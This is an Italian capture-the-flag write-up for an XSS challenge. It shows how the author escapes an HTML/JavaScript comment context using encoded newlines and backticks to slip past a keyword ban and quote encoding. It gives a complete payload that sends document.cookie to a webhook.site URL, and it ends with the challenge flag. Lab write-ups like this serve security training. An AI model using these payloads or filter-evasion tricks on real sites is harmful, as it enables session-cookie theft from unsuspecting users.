@@ -1,0 +1,50 @@
+Vedo che il sito è vulnerabile a XSS mettendo nella sezione della richiesta un tag <script></script>
+allora mando una richiesta per vedere se riesco a sfruttare la vulnerabilità: <script>alert(2)</script>
+
+Ma vedo che non funziona, quindi provo comunque ad usare la vecchia vulnerabilità e provo a farmi una fetch:
+<script>fetch("https://webhook.site/86fb9b24-0a21-43f7-a5af-2a054e6cb9fb/")</script>
+
+Ma ugualmente non funziona, faccio l'analisi della pagina quando eseguo la richiesta e vedo che il mio input viene inserito in un tag 
+<script><script>, dentro un commento html, dentro un commento javascript:
+
+<script>
+    <!--\\[INPUT] -->
+<script>
+
+Vedo che i classici metodi per uscirnne non funzionano:
+- La parola "script" è bannata
+- Virgolette singole e doppie sono encodate e quindi non funzionano.
+
+Per uscirne allora encodo io dei caratteri speciali:
+- %0A --> Line Feed (Va a capo)
+- // Commento javascript
+
+Unendo queste due cose posso fare una cosa del genere:
+
+%0A alert(2)%0A//
+
+ottenendo il mio input in questo modo
+
+<script>
+    <!--\\
+    [INPUT]
+    \\-->
+<script>
+
+In questo modo il mio input è un codice javascript legittimo. Il problema ora nasce dal fatto che io non posso usare le virgolette,che mi servono per indicare il mio indirizzo dove fare pingback per la fetch. Le provo TUTTE e scopo alla fine che il backtick non è bannato, quindi uso quello, facendo diventare il mio input: 
+
+%0Afetch(`https://webhook.site/86fb9b24-0a21-43f7-a5af-2a054e6cb9fb`+ document.cookie)%0A//
+
+Ora nell'url il simbolo di % viene encodato come "%25" ma a noi non ci da fastidio in quanto posso cancellare a mano il "25" dall'url generato, ottenendo da questo:
+
+http://xss5.challs.cyberchallenge.it/?html=%250Afetch%28%60https%3A%2F%2Fwebhook.site%2F86fb9b24-0a21-43f7-a5af-2a054e6cb9fb%60%2B+document.cookie%29%250A%2F%2F
+
+Questo:
+
+http://xss5.challs.cyberchallenge.it/?html=%0Afetch%28%60https%3A%2F%2Fwebhook.site%2F86fb9b24-0a21-43f7-a5af-2a054e6cb9fb%60%2B+document.cookie%29%0A%2F%2F
+
+che mi fa ottenere un pingback legittimo e funzionante.
+
+Inserisco quindi nel riquadro dell'admin l'url generato ottenendo la flag:
+
+CCIT%7Bb3535b8581413dead284efc6a5d1813a%7D --> CCIT{b3535b8581413dead284efc6a5d1813a}
